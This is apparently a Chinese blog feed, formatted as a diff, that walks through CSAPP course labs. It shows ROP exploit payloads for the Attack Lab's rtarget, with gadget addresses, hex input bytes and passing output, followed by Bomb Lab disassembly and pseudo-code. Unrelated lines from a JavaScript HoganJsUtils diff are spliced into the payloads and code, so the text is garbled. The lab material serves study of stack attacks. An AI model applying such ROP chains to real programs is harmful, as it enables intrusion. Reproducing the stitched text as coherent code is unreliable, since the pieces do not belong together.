+</code></pre></div></div> <p>按照要求找到<code class="language-plaintext highlighter-rouge">start_farm</code> 和 <code class="language-plaintext highlighter-rouge">mid_farm</code>之间的汇编代码。根据需求，我们需要修改<code class="language-plaintext highlighter-rouge">%rdi</code>寄存器的值，并将执行的<code class="language-plaintext highlighter-rouge">PC</code>跳转到<code class="language-plaintext highlighter-rouge">touch2</code>函数的位置。首先查看cookie的值（方法同<code class="language-plaintext highlighter-rouge">Phase 2</code>）为<code class="language-plaintext highlighter-rouge">0x59b997fa</code> 。现在需要将这个值放入栈中并在小工具中将<code class="language-plaintext highlighter-rouge">popq</code>到某个寄存器中，在执行寄存器<code class="language-plaintext highlighter-rouge">movq</code>指令即可。</p> <p>观察工具代码部分有如下代码</p> <pre><code class="language-asm">00000000004019a7 &lt;addval_219&gt;:
+  4019a7:	8d 87 51 73 58 90    	lea    -0x6fa78caf(%rdi),%eax
+  4019ad:	c3                   	ret
+</code></pre> <p>这里最后的<code class="language-plaintext highlighter-rouge">58 90 c3</code> 分别对应三个指令<code class="language-plaintext highlighter-rouge">popq %rax</code> 、<code class="language-plaintext highlighter-rouge">nop</code> 、<code class="language-plaintext highlighter-rouge">ret</code>，所以我们可以在栈中存放同上面的值<code class="language-plaintext highlighter-rouge">0x59b997fa</code> 将其移动到<code class="language-plaintext highlighter-rouge">%rax</code>中。</p> <p>接下来我们抱着目的性的找<code class="language-plaintext highlighter-rouge">movq %rax %rdi</code> , 也就是<code class="language-plaintext highlighter-rouge">48 89 c7</code>观察以下函数满足规则发现</p> <pre><code class="language-asm">00000000004019c3 &lt;setval_426&gt;:
+  4019c3:	c7 07 48 89 c7 90    	movl   $0x90c78948,(%rdi)
+  4019c9:	c3                   	ret
+</code></pre> <p>因此这个栈中的代码放置应该如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>1: 0x00000000004019ab   //addr &lt;addval_219&gt; + 4
+2: 0x0000000059b997fa		//需要的值用于popq
+3: 0x00000000004019c5 	//addr &lt;setval_426&gt; + 2
+4: 0x00000000004017ec 	//addr &lt;touch2&gt;
+</code></pre></div></div> <p>转换为二进制代码如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+ab 19 40 00 00 00 00 00
+fa 97 b9 59 00 00 00 00
+c5 19 40 00 00 00 00 00
+ec 17 40 00 00 00 00 00
+</code></pre></div></div> <p>最终执行结果如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_4.txt | ./rtarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch2!: You called touch2<span class="o">(</span>0x59b997fa<span class="o">)</span>
+Valid solution <span class="k">for </span>level 2 with target rtarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:rtarget:2
+</code></pre></div></div> <h3 id="part2-level3-phase-5">Part2 Level3 (Phase 5)</h3> <p>这个部分就完全如法炮制的执行到<code class="language-plaintext highlighter-rouge">Phase 3</code>即可。通过上一题知道，其实执行到<code class="language-plaintext highlighter-rouge">touch</code>部分应该是和<code class="language-plaintext highlighter-rouge">ctarget</code>共用的代码段，所以可以直接认为需要的字符串参数为<code class="language-plaintext highlighter-rouge">0x59b997fa</code>即可。</p> <p>但是当栈的位置不可知时只能利用<code class="language-plaintext highlighter-rouge">%rsp</code>指针的相对值，意味着我们需要计算出偏移量，对于这道题中如何加偏移量是重点。文档中其实没有给出任何执行运算的二进制代码，因此我们需要自己找。通过查找发现并没有<code class="language-plaintext highlighter-rouge">add</code>指令的操作码<code class="language-plaintext highlighter-rouge">83</code>，但是有<code class="language-plaintext highlighter-rouge">lea</code> 的函数如下</p> <pre><code class="language-asm">00000000004019d6 &lt;add_xy&gt;:
+  4019d6:	48 8d 04 37          	lea    (%rdi,%rsi,1),%rax
+  4019da:	c3                   	ret
+</code></pre> <p>所以根据提供的函数，我们可以大致写出以下思路</p> <pre><code class="language-asm">popq %rax
+(偏移量)
+movl %eax, %edx
+movl %edx, %ecx
+movl %ecx, %esi
+movq %rsp, %rax
+movq %rax, %rdi
+lea (%rdi, %rsi, 1), %rax
+movq %rax, %rdi
+touch3
+string
+</code></pre> <p>偏移量为取出<code class="language-plaintext highlighter-rouge">%rsp</code>的值到<code class="language-plaintext highlighter-rouge">string</code>的距离，为<code class="language-plaintext highlighter-rouge">8 * 4 = 32B</code> 也就是<code class="language-plaintext highlighter-rouge">0x20</code></p> <p>如上图的思路可以转换为二进制代码如下：</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
 
--  HoganJsUtils.prototype.render = function(namespace, view, params, configuration) {
--    var template = this.template(namespace, view, configuration);
-+  HoganJsUtils.prototype.render = function(namespace, view, params) {
-+    var template = this.template(namespace, view);
-     if (template) {
-       return template.render(params);
-     }
-@@ -27,17 +28,16 @@
-     return null;
-   };
+ab 19 40 00 00 00 00 00
+20 00 00 00 00 00 00 00
 
--  HoganJsUtils.prototype.template = function(namespace, view, configuration) {
--    var config = configuration || {};
-+  HoganJsUtils.prototype.template = function(namespace, view) {
-     var templateKey = this._templateKey(namespace, view);
+dd 19 40 00 00 00 00 00 /* movl %eax, %edx */
+69 1a 40 00 00 00 00 00 /* movl %edx, %ecx */
+27 1a 40 00 00 00 00 00 /* movl %ecx, %esi */
+06 1a 40 00 00 00 00 00 /* movq %rsp, %rax */
+c5 19 40 00 00 00 00 00 /* movq %rax, %rdi  */
+d6 19 40 00 00 00 00 00 /* lea (%rdi, %rsi, 1), %rax */
+c5 19 40 00 00 00 00 00 /* movq %rax, %rdi */
+fa 18 40 00 00 00 00 00 /* touch3 */
+35 39 62 39 39 37 66 61 00 /* string */
 
--    return this._getTemplate(templateKey, config);
-+    return this._getTemplate(templateKey);
-   };
+</code></pre></div></div> <p>最后运行结果如下：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_5.txt | ./rtarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch3!: You called touch3<span class="o">(</span><span class="s2">"59b997fa"</span><span class="o">)</span>
+Valid solution <span class="k">for </span>level 3 with target rtarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:rtarget:3
+</code></pre></div></div> <h2 id="总结">总结</h2> <p>这个实验总体来说难度不大，但是很有趣味性，通过对栈溢出的攻击，让我们明白程序检测栈是否溢出的重要性。（不过到最后一题才看到<code class="language-plaintext highlighter-rouge">hex2raw</code>支持注释，对实验的便捷性还是提供一定帮助。）</p>]]></content><author><name></name></author><category term="CSAPP"/><category term="C"/><summary type="html"><![CDATA[本文以记录个人学习CSAPP的过程，使用blog的方式记录能更专注的思考，不至于走马观花式的做实验。同时我关注的不仅是实验本身还有实验中使用工具的学习。]]></summary></entry><entry><title type="html">CSAPP深入理解计算机系统 Lab2(bomb Lab) 详解</title><link href="https://lcjd99.github.io/blog/2023/csapp-lab2/" rel="alternate" type="text/html" title="CSAPP深入理解计算机系统 Lab2(bomb Lab) 详解"/><published>2023-10-15T22:51:47+00:00</published><updated>2023-10-15T22:51:47+00:00</updated><id>https://lcjd99.github.io/blog/2023/csapp-lab2</id><content type="html" xml:base="https://lcjd99.github.io/blog/2023/csapp-lab2/"><![CDATA[<blockquote> <p>本文以记录个人学习CSAPP的过程，使用blog的方式记录能更专注的思考，不至于走马观花式的做实验。同时我关注的不仅是实验本身还有实验中使用工具的学习。</p> </blockquote> <h2 id="实验说明">实验说明</h2> <p>本实验通过逆向的方式模拟拆炸弹的过程，炸弹共有6道锁，我们需要逐一破解每一道锁，最终拆除炸弹。我们可以通过执行<code class="language-plaintext highlighter-rouge">./bomb</code>开始输入密码，也可以把密码输入到任意文件中作为参数传递给<code class="language-plaintext highlighter-rouge">./bomb</code>，例如<code class="language-plaintext highlighter-rouge">./bomb passwords.txt</code></p> <p>在动手实验之前需要仔细阅读<a href="http://csapp.cs.cmu.edu/3e/bomblab.pdf">实验说明</a>, 其中重点阅读<strong>Hints</strong>的章节，这里提供一些提示</p> <ol> <li><strong>gdb</strong>, gdb是一个命令行调试器，我们可以用gdb查看程序的汇编并且轻易的查看内存。这里有一个CMU的简明<a href="https://www.cs.cmu.edu/~gilpin/tutorial/">gdb使用教程</a>，</li> <li><strong>objdump -t</strong> ，这个命令可以打印出炸弹的符号表，符号表会打印出所有函数名和函数地址。我们可以对程序的整体有一个直观的认识，同时快速定位到函数的位置。</li> <li><strong>objdump -d</strong> ，这个命令会直接打印出整个程序的汇编指令</li> <li><strong>prints</strong> 这个命令会打印出可打印的字符串。</li> </ol> <p>还有一些工具能够提供官方文档：</p> <ol> <li><code class="language-plaintext highlighter-rouge">apropos</code>，能够检索并列出本地相关关键词的文档</li> <li><code class="language-plaintext highlighter-rouge">man</code>，能够提供相应的官方文档，使用<code class="language-plaintext highlighter-rouge">man ascii</code>能方便获取到各个字符的ascii码</li> </ol> <blockquote> <p>声明：本文后续转换的代码并被严格的C代码，而是描述思路的伪代码，并没有严格区分指针和值等的表述关系</p> </blockquote> <h2 id="实验具体流程">实验具体流程</h2> <h3 id="准备工作">准备工作</h3> <p>实验提供一个c版本的框架可以让我们快速了解程序的框架，我们看到整个程序中的六个函数是<code class="language-plaintext highlighter-rouge">phase_{1..6}</code>，如果输入字符正确则会拆除炸弹。</p> <h4 id="1-逆向产生汇编代码并保存">1. 逆向产生汇编代码并保存</h4> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>objdump <span class="nt">-d</span> <span class="o">&gt;</span> source.S
+</code></pre></div></div> <p>对于这个项目，我们需要关注其<code class="language-plaintext highlighter-rouge">.text</code>字段，为了方便我们可以删除其他字段。</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>objdump <span class="nt">-t</span> bomb <span class="o">&gt;</span> table.txt
+</code></pre></div></div> <p>这里对其做一些解释。</p> <pre><code class="language-asm">0000000000400ac0	l	d		.init  0000000000000000	.init
+0000000000000000	l	df	*ABS*  0000000000000000	bomb.c
+</code></pre> <p>根据其manual中的解释</p> <blockquote> <p>Here the first number is the symbol’s value (sometimes referred to as its address). The next field is actually a set of characters and spaces indicating the flag bits that are set on the symbol. These characters are described below. Next is the section with which the symbol is associated or <em>ABS</em> if the section is absolute (ie not connected with any section), or <em>UND</em> if the section is referenced in the file being dumped, but not defined there. After the section name comes another field, a number, which for common symbols is the alignment and for other symbol is the size.Finally the symbol’s name is displayed.</p> </blockquote> <ol> <li>第一列是标识符的地址或者值。</li> <li>第二列是一个标记位，具体标记规则见其manual文档，这里给出几个常见的标记 :<code class="language-plaintext highlighter-rouge">l</code>代表本地，<code class="language-plaintext highlighter-rouge">g</code>代表全局，<code class="language-plaintext highlighter-rouge">f</code>代表文件，<code class="language-plaintext highlighter-rouge">F</code>代表函数，<code class="language-plaintext highlighter-rouge">O</code>代表对象。</li> <li>第三列是标识符对应的段，其中<code class="language-plaintext highlighter-rouge">*ABS*</code>代表绝对的位置，<code class="language-plaintext highlighter-rouge">UND</code>代表没有定义在当前程序中。</li> <li>地四列是对齐方式或变量大小</li> <li>最后是标记符名</li> </ol> <h4 id="2使用strings获取">2.使用strings获取</h4> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>strings bomb <span class="o">&gt;</span> strings.txt
+</code></pre></div></div> <p>将数据存储在strings.txt中以便后续使用。</p> <h4 id="3整体逻辑分析">3.整体逻辑分析</h4> <p>定位到其<code class="language-plaintext highlighter-rouge">main</code>的函数的字段，分析其执行逻辑，观察到如下代码段</p> <pre><code class="language-asm">  400e19:	e8 84 05 00 00       	call   4013a2 &lt;initialize_bomb&gt;
+  400e1e:	bf 38 23 40 00       	mov    $0x402338,%edi
+  400e23:	e8 e8 fc ff ff       	call   400b10 &lt;puts@plt&gt;
+  400e28:	bf 78 23 40 00       	mov    $0x402378,%edi
+  400e2d:	e8 de fc ff ff       	call   400b10 &lt;puts@plt&gt;
+  400e32:	e8 67 06 00 00       	call   40149e &lt;read_line&gt;
+</code></pre> <p>在这里是炸弹的初始化阶段，<code class="language-plaintext highlighter-rouge">edi</code>寄存器用于传递参数作为存储数据的位置，也就是说这里是输出程序的第一个炸弹提示语的地方，我们可以通过<code class="language-plaintext highlighter-rouge">gdb</code>进行验证。</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gdb bomb
+</code></pre></div></div> <p>进入gdb界面后我们通过<code class="language-plaintext highlighter-rouge">b main</code>将断点设置在<code class="language-plaintext highlighter-rouge">main</code>开始处，并通过<code class="language-plaintext highlighter-rouge">r</code>，执行到断点处。执行如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> x/s 0x402338
+0x402338:   <span class="s2">"Welcome to my fiendish little bomb. You have 6 phases with"</span>
+</code></pre></div></div> <p>验证和推理一致，我同样可以在Strings.txt中找到这个字符串，这样我们就知道几个工具的用途，接下来就需要灵活应用来拆除炸弹了。</p> <h3 id="phase_1">phase_1</h3> <p>第一个密码的破解我们首先定位到main函数中的</p> <pre><code class="language-asm">  400e32:	e8 67 06 00 00       	call   40149e &lt;read_line&gt;
+  400e37:	48 89 c7             	mov    %rax,%rdi
+  400e3a:	e8 a1 00 00 00       	call   400ee0 &lt;phase_1&gt;
+</code></pre> <p>以下部分是对程序的深入探索，单纯解题可以跳到分割线后。</p> <hr/> <p>我们知道这里将这里将函数<code class="language-plaintext highlighter-rouge">read_line</code>的返回值地址作为函数<code class="language-plaintext highlighter-rouge">phase_1</code>的参数传递</p> <p>先看到函数<code class="language-plaintext highlighter-rouge">read_line</code>，根据函数名我们大致推测这是简单读入一行字符，但是不知道是否还有其他操作。根据其中调用的函数<code class="language-plaintext highlighter-rouge">skip</code>理解其含义（理解的过程中可以对照table.txt中的变量确定大小和位置,借用gdb确定其值），将<code class="language-plaintext highlighter-rouge">skip</code>写出伪代码大概如下：</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">skip</span><span class="p">(){</span>
+  <span class="k">do</span><span class="p">{</span>
+      <span class="c1">//这里有一段很令人迷惑的汇编会在最后彩蛋部分解释</span>
+		<span class="p">...</span>
+    <span class="n">rdi</span> <span class="o">=</span> <span class="mh">0x603780</span><span class="p">;</span>
+    <span class="n">rdx</span> <span class="o">=</span> <span class="p">(</span><span class="n">stdin</span><span class="p">);</span>
+    <span class="n">esi</span> <span class="o">=</span> <span class="mi">80</span><span class="p">;</span>
+    <span class="c1">// 如果读到函数会返回地址，如果未读到返回空</span>
+    <span class="n">rax</span><span class="o">=</span> <span class="n">fgets</span><span class="p">(</span><span class="n">addr</span><span class="o">=</span> <span class="n">rdi</span><span class="p">,</span> <span class="n">size</span><span class="o">=</span> <span class="n">esi</span><span class="p">,</span> <span class="n">stream</span> <span class="o">=</span> <span class="n">rdx</span><span class="p">);</span>
+    <span class="n">rbx</span> <span class="o">=</span> <span class="n">rax</span><span class="p">;</span>
+    <span class="k">if</span><span class="p">(</span><span class="n">rax</span> <span class="o">==</span> <span class="mi">0</span><span class="p">)</span> <span class="k">break</span><span class="p">;</span> <span class="c1">//没有读到行</span>
+    <span class="n">rdi</span> <span class="o">=</span> <span class="n">rax</span><span class="p">;</span>
+    <span class="n">eax</span> <span class="o">=</span> <span class="n">blank_line</span><span class="p">(</span><span class="n">rdi</span><span class="p">);</span> <span class="c1">//判断是否为空行</span>
+  <span class="p">}</span><span class="k">while</span><span class="p">(</span><span class="n">eax</span> <span class="o">!=</span> <span class="mi">0</span><span class="p">)</span>
+  <span class="n">rax</span> <span class="o">=</span> <span class="n">rbx</span><span class="p">;</span>
+  <span class="k">return</span> <span class="n">rax</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div> <p><code class="language-plaintext highlighter-rouge">skip</code>会自动跳过空行读取到第一个有数据的行，或者错误的行。</p> <p><strong>read_line()有大量代码用于检测各种输入问题，同时隐藏细节，在彩蛋部分会解释，这里只需要知道这是一个读入一行字符串的函数即可</strong></p> <hr/> <p>接下来正式进入<code class="language-plaintext highlighter-rouge">phase_1</code>的代码</p> <p>我们发现在调用<code class="language-plaintext highlighter-rouge">strings_not_equal</code>时，他仅仅是将<code class="language-plaintext highlighter-rouge">0x402400</code>传递给第二个参数<code class="language-plaintext highlighter-rouge">esi</code>，而第一个参数是传入函数的参数可以写出如下伪代码</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">phase_1</span><span class="p">(</span><span class="n">rdi</span><span class="p">){</span>
+	<span class="n">esi</span> <span class="o">=</span> <span class="mh">0x402400</span><span class="p">;</span>
+	<span class="n">eax</span> <span class="o">=</span> <span class="n">strings_not_equals</span><span class="p">(</span><span class="n">rdi</span><span class="p">,</span> <span class="n">esi</span><span class="p">);</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">eax</span> <span class="o">!=</span> <span class="mi">0</span><span class="p">){</span>
+		<span class="n">explode_bomb</span><span class="p">();</span> <span class="c1">//爆炸</span>
+	<span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>看到<code class="language-plaintext highlighter-rouge">strings_not_equals</code>的代码可以转化为</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">strings_not_equals</span><span class="p">(</span><span class="n">rdi</span><span class="p">,</span> <span class="n">rsi</span><span class="p">){</span>
+	<span class="c1">//第一个字符串</span>
+	<span class="n">rbx</span> <span class="o">=</span> <span class="n">rdi</span><span class="p">;</span>
+	<span class="c1">//第二个字符串</span>
+	<span class="n">rbp</span> <span class="o">=</span> <span class="n">rsi</span><span class="p">;</span>
+	<span class="n">eax</span> <span class="o">=</span> <span class="n">string_length</span><span class="p">(</span><span class="n">rdi</span><span class="p">);</span>
+	<span class="c1">//r12d 存长度</span>
+	<span class="n">r12d</span> <span class="o">=</span> <span class="n">eax</span><span class="p">;</span>
+	<span class="n">rdi</span> <span class="o">=</span> <span class="n">rbp</span><span class="p">;</span>
+	<span class="n">eax</span> <span class="o">=</span> <span class="n">string_length</span><span class="p">(</span><span class="n">rdi</span><span class="p">);</span>
+  <span class="k">if</span><span class="p">(</span><span class="n">eax</span> <span class="o">!=</span> <span class="n">r12d</span><span class="p">)</span> <span class="n">retrun</span> <span class="n">eax</span> <span class="o">=</span> <span class="n">edx</span> <span class="o">=</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="n">eax</span> <span class="o">=</span> <span class="o">*</span><span class="p">(</span><span class="n">rbx</span><span class="p">);</span>
+	<span class="k">for</span><span class="p">(</span><span class="n">al</span> <span class="o">!=</span> <span class="mi">0</span><span class="p">){</span>
+		<span class="k">if</span><span class="p">(</span><span class="n">al</span> <span class="o">!=</span> <span class="o">*</span><span class="p">(</span><span class="n">rbp</span><span class="p">))</span> <span class="n">retrun</span> <span class="n">eax</span> <span class="o">=</span> <span class="n">edx</span> <span class="o">=</span> <span class="mi">1</span><span class="p">;</span>
+		<span class="n">rbx</span><span class="o">++</span><span class="p">;</span>
+		<span class="n">rbp</span><span class="o">++</span><span class="p">;</span>
+		<span class="n">eax</span> <span class="o">=</span> <span class="o">*</span><span class="p">(</span><span class="n">rbx</span><span class="p">);</span>
+	<span class="p">}</span>
+	<span class="k">return</span> <span class="n">eax</span> <span class="o">=</span> <span class="n">edx</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>其实就是正常的判断是否相等的代码。</p> <p>所有只需要通过gdb找到<code class="language-plaintext highlighter-rouge">0x402400</code>位置的字符串即可</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> x/s 0x402400
+0x402400:       <span class="s2">"Border relations with Canada have never been better."</span>
+</code></pre></div></div> <p>这个字符串即结果</p> <h3 id="phase_2">phase_2</h3> <p>调用函数前的过程详见<em>phase_1</em>的解析，我们直接关注到调用的函数内部。</p> <p>函数中调用<code class="language-plaintext highlighter-rouge">read_six_number</code>函数的解析如下</p> <p>这个函数其实让我们看到机器在参数多于寄存器能表达的数量是所做的工作，利用栈来保存结果指针的位置。该函数所做的工作就是将<code class="language-plaintext highlighter-rouge">rsi</code>传递过来的参数（也就是需要存储的指针）分别存在6个变量中以便<code class="language-plaintext highlighter-rouge">sscanf</code>调用时能够存储到正确的位置。</p> <p>首先我们看到sscanf的声明如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kt">int</span> <span class="nf">sscanf</span><span class="p">(</span><span class="k">const</span> <span class="kt">char</span> <span class="o">*</span><span class="kr">restrict</span> <span class="n">str</span><span class="p">,</span> <span class="k">const</span> <span class="kt">char</span> <span class="o">*</span><span class="kr">restrict</span> <span class="n">format</span><span class="p">,</span> <span class="p">...);</span>
+</code></pre></div></div> <p>而这里传递的第二个参数对应于<code class="language-plaintext highlighter-rouge">format</code>,我们通过<code class="language-plaintext highlighter-rouge">gdb</code>查看对应的寄存器<code class="language-plaintext highlighter-rouge">$esi</code>位置<code class="language-plaintext highlighter-rouge">0x4025c3</code>可知</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> x/s 0x4025c3
+0x4025c3:       <span class="s2">"%d %d %d %d %d %d"</span>
+</code></pre></div></div> <p>所需要解析的是6个32位整数，对应每个变量大小为4B，也和代码中以4B为基准将指针记入寄存器相同。</p> <p>我们可以看到6个整数指针的对应关系如下:</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>str			$rdi
+format	$rsi
+arg0		$rdx
+arg1		$rcx
+arg2		$r8
+arg3		$r9
+arg4		($rsp)
+arg5		($rsp + 8)
+</code></pre></div></div> <p>这样就能把6个整数从字符串中解析到指针<code class="language-plaintext highlighter-rouge">$rsi</code>所指向的地址中，下面看回<code class="language-plaintext highlighter-rouge">phase_2</code>可以表示为如下伪代码</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">phase_2</span><span class="p">(</span><span class="n">rdi</span><span class="p">){</span>
+	<span class="n">rsi</span> <span class="o">=</span> <span class="n">rsp</span><span class="p">;</span>
+	<span class="n">read_six_numbers</span><span class="p">(</span><span class="n">rdi</span><span class="p">,</span> <span class="n">rsi</span><span class="p">);</span> <span class="c1">//将6个数据从rdi字符串中读入rsp位置中</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">rsp</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="o">!=</span> <span class="mi">1</span><span class="p">)</span> <span class="p">{</span>
+		<span class="n">explode_bomb</span><span class="p">();</span>
+	<span class="p">}</span>
 
--  HoganJsUtils.prototype._getTemplate = function(templateKey, config) {
-+  HoganJsUtils.prototype._getTemplate = function(templateKey) {
-     var template;
+	<span class="k">for</span><span class="p">(</span><span class="n">i</span><span class="o">=</span><span class="mi">1</span><span class="p">;</span> <span class="n">i</span><span class="o">&lt;</span><span class="mi">6</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">){</span>
+		<span class="k">if</span><span class="p">(</span><span class="n">rsp</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">!=</span> <span class="n">rsp</span><span class="p">[</span><span class="n">i</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span> <span class="o">+</span> <span class="n">rsp</span><span class="p">[</span><span class="n">i</span><span class="o">-</span><span class="mi">1</span><span class="p">]){</span>
+			<span class="n">explode_bomb</span><span class="p">();</span>
+		<span class="p">}</span>
+	<span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>所有可以知道第二个密码应该是</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>1 2 4 8 16 32
+</code></pre></div></div> <h3 id="phase_3">phase_3</h3> <p>开始读取两个整数的操作和<code class="language-plaintext highlighter-rouge">phase_2</code>完全相同，后面的部分核心的语句为</p> <pre><code class="language-asm"> 400f75: ff 24 c5 70 24 40 00  jmp    *0x402470(,%rax,8)
+</code></pre> <p>我们在<code class="language-plaintext highlighter-rouge">gdb</code>里打印对应内存信息如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> x/x <span class="k">*</span>0x402470
+0x400f7c &lt;phase_3+57&gt;:  0xb8
+</code></pre></div></div> <p>说明这里对应的就是<code class="language-plaintext highlighter-rouge">&lt;phase_3+57&gt; + 8 * $rax</code>，而观察发现下面的代码正好每两行占用内存空间为8B，所有这就是一个switch语句。伪代码如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">phase_3</span><span class="p">(</span><span class="n">rdi</span><span class="p">){</span>
+	<span class="n">rdx</span> <span class="o">=</span> <span class="n">rsp</span> <span class="o">+</span> <span class="mi">8</span><span class="p">;</span>
+	<span class="n">rcx</span> <span class="o">=</span> <span class="n">rsp</span> <span class="o">+</span> <span class="mi">12</span><span class="p">;</span>
+	<span class="n">rax</span> <span class="o">=</span> <span class="n">sscanf</span><span class="p">(</span><span class="n">rdi</span><span class="p">,</span> <span class="n">rsi</span><span class="p">,</span> <span class="n">rdx</span><span class="p">,</span> <span class="n">rcx</span><span class="p">);</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">rax</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="o">&amp;&amp;</span> <span class="p">(</span><span class="n">rsp</span><span class="o">+</span><span class="mi">8</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">7</span><span class="p">){</span>
+		<span class="k">switch</span><span class="p">((</span><span class="n">rax</span><span class="p">)){</span>
+		<span class="k">case</span> <span class="mi">0</span><span class="p">:</span>
+			<span class="n">eax</span> <span class="o">=</span> <span class="mh">0xcf</span><span class="p">;</span>
+			<span class="k">break</span><span class="p">;</span>
+		<span class="p">..</span>  <span class="c1">//后续省略</span>
+		<span class="p">}</span>
+		<span class="k">if</span><span class="p">(</span> <span class="p">(</span><span class="n">rsp</span> <span class="o">+</span> <span class="mi">12</span><span class="p">)</span> <span class="o">!=</span> <span class="n">eax</span><span class="p">){</span>
+			<span class="n">explode_bomb</span><span class="p">();</span>
+		<span class="p">}</span>
+	<span class="p">}</span><span class="k">else</span><span class="p">{</span>
+		<span class="n">explode_bomb</span><span class="p">();</span>
+	<span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>所有本题的答案有八组，任意选择其中的一组即可，我选择 <code class="language-plaintext highlighter-rouge">0 207</code></p> <h3 id="phase_4">phase_4</h3> <p>本题前面读入两个整数的过程和<code class="language-plaintext highlighter-rouge">phase_3</code>相同，为便于分析逻辑可以直接替换变量名，容易转换为如下形式</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">phase_4</span><span class="p">(</span><span class="n">str</span><span class="p">){</span>
+	<span class="n">sscanf</span><span class="p">(</span><span class="n">str</span><span class="p">,</span> <span class="s">"%d %d"</span><span class="p">,</span> <span class="n">a</span><span class="p">,</span> <span class="n">b</span><span class="p">);</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">a</span> <span class="o">&gt;</span> <span class="mi">15</span><span class="p">){</span>
+		<span class="n">explode_bomb</span><span class="p">();</span>
+	<span class="p">}</span>
+	<span class="n">ans</span> <span class="o">=</span> <span class="n">func4</span><span class="p">(</span><span class="n">a</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">15</span><span class="p">);</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">ans</span> <span class="o">!=</span> <span class="mi">0</span> <span class="o">||</span> <span class="n">b</span> <span class="o">!=</span> <span class="mi">0</span><span class="p">){</span>
+		<span class="n">explode_bomb</span><span class="p">();</span>
+	<span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>下面重点放在<code class="language-plaintext highlighter-rouge">func4</code>函数中，我们看到这个函数需要三个参数，分析函数后可以将其转化为以下递归函数，</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">func4</span><span class="p">(</span><span class="n">rdi</span><span class="p">,</span> <span class="n">rsi</span><span class="p">,</span> <span class="n">rdx</span><span class="p">){</span>
+	<span class="n">eax</span> <span class="o">=</span> <span class="p">(</span><span class="n">rdx</span><span class="p">)</span> <span class="o">-</span> <span class="p">(</span><span class="n">rsi</span><span class="p">);</span>
+	<span class="n">ecx</span> <span class="o">=</span> <span class="p">(</span><span class="kt">unsigned</span><span class="p">)(</span><span class="n">eax</span><span class="p">)</span> <span class="o">&gt;&gt;</span> <span class="mi">31</span><span class="p">;</span>
+	<span class="n">eax</span> <span class="o">+=</span> <span class="n">ecx</span><span class="p">;</span>
+	<span class="n">eax</span> <span class="o">&gt;&gt;</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="n">ecx</span> <span class="o">=</span> <span class="n">rax</span> <span class="o">+</span> <span class="n">rsi</span> <span class="o">+</span> <span class="mi">1</span><span class="p">;</span>
+	<span class="k">if</span><span class="p">(</span><span class="n">ecx</span> <span class="o">&lt;=</span> <span class="n">edi</span><span class="p">){</span>
